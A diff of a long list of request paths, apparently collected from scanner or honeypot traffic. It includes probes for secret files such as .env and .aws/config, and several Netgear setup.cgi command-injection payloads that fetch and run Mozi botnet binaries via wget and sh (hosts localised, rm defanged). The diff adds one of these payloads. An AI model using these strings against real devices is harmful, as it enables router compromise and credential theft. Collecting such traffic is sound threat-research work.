@@ -5,9 +5,9 @@ SDK/webLanguage
 robots.txt
 .env.production
 .env.bak
-.env.local
 get
 ip.cypher.rest:443
+.env.local
 app/.env
 .env.save
 api/.env
@@ -169,6 +169,7 @@ bot/.env
 docs/.env
 favicon.ico/
 .aws/config
+aab8
 aws.yml
 back/.env
 configuration.json
@@ -176,7 +177,6 @@ data/.env
 env-config.js
 server.js
 services/.env
-aab8
 assets/config.json
 bak/.env
 beta/.env
@@ -5868,6 +5868,7 @@ settings.toml
 settings.zip
 setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=`cd${IFS}/tmp;rm${IFS}-rf${IFS}wget.sh;wget${IFS}http://127.0.0.1/wget.sh;busybox${IFS}wget${IFS}http://127.0.0.1/wget.sh;sh${IFS}wget.sh${IFS}netgear;`
 setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=rm_DEFANGED+/tmp/*;wget+http://127.0.0.1:35486/Mozi.m+-O+/tmp/netgear;sh+netgear&curpath=/&currentsetting.htm=1
+setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=rm_DEFANGED+/tmp/*;wget+http://127.0.0.1:40623/Mozi.m+-O+/tmp/netgear;sh+netgear&curpath=/&currentsetting.htm=1
 setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=rm_DEFANGED+/tmp/*;wget+http://127.0.0.1:43816/Mozi.m+-O+/tmp/netgear;sh+netgear&curpath=/&currentsetting.htm=1
 setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=rm_DEFANGED+/tmp/*;wget+http://127.0.0.1:47090/Mozi.m+-O+/tmp/netgear;sh+netgear&curpath=/&currentsetting.htm=1
 setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=rm_DEFANGED+/tmp/*;wget+http://127.0.0.1:47988/Mozi.m+-O+/tmp/netgear;sh+netgear&curpath=/&currentsetting.htm=1
